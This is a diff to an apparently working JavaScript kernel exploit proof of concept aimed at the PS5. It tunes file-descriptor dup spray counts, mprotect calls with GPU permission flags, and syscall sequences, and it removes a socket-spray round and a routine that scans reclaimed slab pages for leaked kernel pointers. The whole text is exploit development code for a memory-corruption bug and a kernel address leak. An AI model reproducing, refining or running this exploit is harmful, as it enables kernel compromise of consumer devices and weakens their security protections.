@@ -78,8 +78,8 @@ const P722_SHMBIG = 0x200000;
 const P722_GC_SUBMIT = 0xc0108102;
 const P722_PAT = 0x4141414141414141n;
 const P722_PRE_TOTAL = 4000;
-const P722_POST_TOTAL = 4120;
-const P722_TOTAL_DUPS = P722_PRE_TOTAL + P722_POST_TOTAL; // 8120
+const P722_POST_TOTAL = 4220;
+const P722_TOTAL_DUPS = P722_PRE_TOTAL + P722_POST_TOTAL; // 8220
 const P722_CLOSE_PER_ROUND = 690;
 const P722_FAKE_FLAGS = 0x1234567b;
 const P722_RUNLEN = 44;
@@ -544,28 +544,12 @@ function poc_run() {
     calls.push(p722S(74, [P722_P2, P722_VPLEN, P722_PROT_R | P722_PROT_W | P722_PROT_GPU_R], 'mprotectCOW2'));
     calls.push(p722S(74, [P722_P2, P722_VPLEN, P722_PROT_R | P722_PROT_W | P722_PROT_GPU_R | P722_PROT_GPU_W], 'mprotectGPUW2'));
     calls.push(p722S(480, [q.shm2Fd, 0], 'trunc2'));
-    // FAT PS5: socket spray after donor free — pool 0 UMA slab reclaim
-    // struct socket has so_comp TAILQ with self-ref tqh_last → &tqh_first
-    for (let si = 0; si < 10; si++) {
-      calls.push(p722S(97, [2, 1, 0], 'sk' + si));
-    }
-    calls.push({ raw: p722DupRaw(t, q.zeroFd, 498), tag: 'd9b' });
+    calls.push({ raw: p722DupRaw(t, q.zeroFd, 598), tag: 'd9b' });
     calls.push(p722E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
   }
-  if (R === 10) {
-    // FAT PS5: dedicated socket spray round — 150 sockets to exhaust zone + reclaim donor pages
-    if (q.stop) return [p722E()];
-    const calls = [];
-    for (let si = 0; si < 150; si++) {
-      calls.push(p722S(97, [2, 1, 0], 'skR10_' + si));
-    }
-    calls.push(p722E());
-    q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
-    return calls;
-  }
-  if (R >= 11 && R <= 14) {
+  if (R >= 10 && R <= 14) {
     if (q.stop) return [p722E()];
     const calls = [];
     calls.push({ raw: p722DupRaw(t, q.zeroFd, 680), tag: 'd' + R });
@@ -998,37 +982,6 @@ function poc_done() {
     let tails = c1.tails; let useC2 = false;
     if (tails.length === 0 && c2.tails.length > 0) { tails = c2.tails; useC2 = true; }
     q.leakCand = tails.map(t => `${useC2 ? 'c2:' : ''}p${t.pg}:0x${t.val}:z${t.zero}`);
-    // FAT PS5: if no kstack tails, scan ALL offsets on donor pages for ANY DMAP pointer
-    // Catches: socket so_comp self-ref, UMA slab header keg ptr, any kernel metadata
-    if (tails.length === 0) {
-      const scanSrc = [c1, c2];
-      const srcLabel = ['c1', 'c2'];
-      const fatPtrs = [];
-      for (let si = 0; si < 2; si++) {
-        const sc = scanSrc[si];
-        if (!sc.b) continue;
-        for (let pg = 0; pg < P722_PAGES && fatPtrs.length < 20; pg++) {
-          for (let off = 0; off < P722_SZ && fatPtrs.length < 20; off += 8) {
-            const val = p722U64(sc.b, pg * P722_SZ + off);
-            if (val >= 0xffffff8000000000n && val < 0xffffffc000000000n) {
-              fatPtrs.push({si, pg, off, val});
-            }
-          }
-        }
-      }
-      if (fatPtrs.length > 0) {
-        for (const fp of fatPtrs.slice(0, 10)) {
-          const pageVal = fp.val & ~0xFFFn;
-          const inPage = Number(fp.val & 0xFFFn);
-          p722Sync('P722FAT', `${srcLabel[fp.si]}:p${fp.pg}+0x${fp.off.toString(16)}=0x${fp.val.toString(16)}|inPage=0x${inPage.toString(16)}|pageBase=0x${pageVal.toString(16)}`);
-          if (tails.length < 3) {
-            tails.push({pg: fp.pg, off: fp.off, val: pageVal.toString(16), big: pageVal, zero: 0});
-            if (fp.si === 1) useC2 = true;
-          }
-        }
-      }
-      q.leakCand = tails.map(t => `p${t.pg}:0x${t.val}:z${t.zero}`);
-    }
     q.leak = q.leakCand.length > 0 ? q.leakCand[0] : 'none';
     q.wantFake = p722FgetflExpected(P722_FAKE_FLAGS);
     q.slotWant = [];
